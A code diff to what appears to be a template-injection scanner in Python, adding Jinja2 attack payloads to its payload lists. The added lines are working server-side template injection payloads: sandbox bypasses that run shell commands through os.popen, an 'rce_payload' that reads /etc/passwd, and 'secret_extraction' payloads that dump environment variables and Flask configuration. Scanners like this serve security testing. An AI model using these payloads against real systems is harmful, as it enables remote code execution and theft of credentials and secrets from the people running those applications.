@@ -32,8 +32,17 @@ class SSTIScanner:
                 "{{request}}",
                 "{{''.__class__.__mro__[1].__subclasses__()}}",
                 "{{config.items()}}",
+                # ADVANCED: Sandbox bypass payloads
+                "{{lipsum.__globals__['os'].popen('id').read()}}",
+                "{{cycler.__init__.__globals__.os.popen('id').read()}}",
+                "{{joiner.__init__.__globals__.os.popen('id').read()}}",
+                "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
             ],
-            'rce_payload': "{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}",
+            'rce_payload': "{{lipsum.__globals__['os'].popen('cat /etc/passwd').read()}}",
+            'secret_extraction': [
+                "{{config.__class__.__init__.__globals__['os'].environ}}",
+                "{{get_flashed_messages.__globals__['current_app'].config}}"
+            ],
             'indicators': ['jinja', 'flask', 'django-jinja']
         },
         'twig': {
